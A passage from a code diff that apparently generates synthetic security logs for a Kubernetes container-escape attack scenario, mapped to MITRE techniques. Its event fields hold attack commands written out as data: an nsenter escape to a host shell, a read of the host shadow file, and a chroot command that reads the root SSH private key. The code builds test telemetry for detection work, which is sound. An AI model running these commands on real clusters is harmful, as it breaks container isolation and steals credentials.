+                    "privileged_hostpath_pod_create", "create:pods", "alert", Severity.HIGH,
+                    "10.30.0.10", "aws_eks", "k8s_cluster",
+                    {
+                        "verb": "create",
+                        "resource": "pods",
+                        "namespace": target_ns,
+                        "pod": pod_name,
+                        "privileged": True,
+                        "host_path": "/",
+                    },
+                    preferred_asset_types=(AssetType.KUBERNETES,),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.EDR, AssetType.WORKSTATION, AssetType.VM_SERVER)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.EDR_PROCESS, start_ts + timedelta(seconds=35),
+                    corr_id, _next_step(), "Privilege Escalation", "T1611",
+                    "container_nsenter_escape", "process_start", "alert", Severity.CRITICAL,
+                    actor.source_ip, "crowdstrike_falcon", "corp_edr",
+                    {
+                        "os_type": "linux",
+                        "os_version": "Ubuntu 24.04 LTS",
+                        "parent_process": "containerd-shim",
+                        "process_name": "nsenter",
+                        "command_line": "nsenter --target 1 --mount --uts --ipc --net --pid -- /bin/sh",
+                        "pid": rng.randint(18000, 36000),
+                        "ppid": rng.randint(1500, 3500),
+                        "edr_detection_name": "ContainerBreakoutViaNsenter",
+                    },
+                    dst_ip_override=actor.source_ip,
+                    preferred_asset_types=(AssetType.EDR, AssetType.VM_SERVER, AssetType.WORKSTATION),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.EDR, AssetType.WORKSTATION)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.EDR_FILE, start_ts + timedelta(seconds=65),
+                    corr_id, _next_step(), "Credential Access", "T1003.008",
+                    "host_shadow_file_read", "file_read", "alert", Severity.CRITICAL,
+                    actor.source_ip, "crowdstrike_falcon", "corp_edr",
+                    {
+                        "os_type": "linux",
+                        "os_version": "Ubuntu 24.04 LTS",
+                        "file_path": "/host/etc/shadow",
+                        "process_name": "cat",
+                        "file_size_bytes": 4096,
+                    },
+                    dst_ip_override=actor.source_ip,
+                    preferred_asset_types=(AssetType.EDR, AssetType.WORKSTATION),
+                )
+            )
+        if topo.has_any_asset_type((AssetType.KUBERNETES,)):
+            events.append(
+                _make_event(
+                    topo, actor, LogSourceType.K8S_AUDIT, start_ts + timedelta(seconds=95),
+                    corr_id, _next_step(), "Privilege Escalation", "T1611",
+                    "k8s_host_chroot_exec", "create:pods/exec", "alert", Severity.HIGH,
+                    "10.30.0.10", "aws_eks", "k8s_cluster",
+                    {
+                        "verb": "create",
+                        "resource": "pods/exec",
+                        "namespace": target_ns,
+                        "pod": pod_name,
+                        "command": "chroot /host /bin/bash -c 'cat /root/.ssh/id_rsa'",
+                    },
+                    preferred_asset_types=(AssetType.KUBERNETES,),
+                )
+            )
+
+    if not events:
+        events.extend(
+            _emit_blind_probe(
+                topo,
+                actor,
+                start_ts,
+                corr_id,
+                _next_step,
+                scenario,
+                rng,
+                domain.corporate_domain,
+                plan,
+            )
+        )
 
     return events
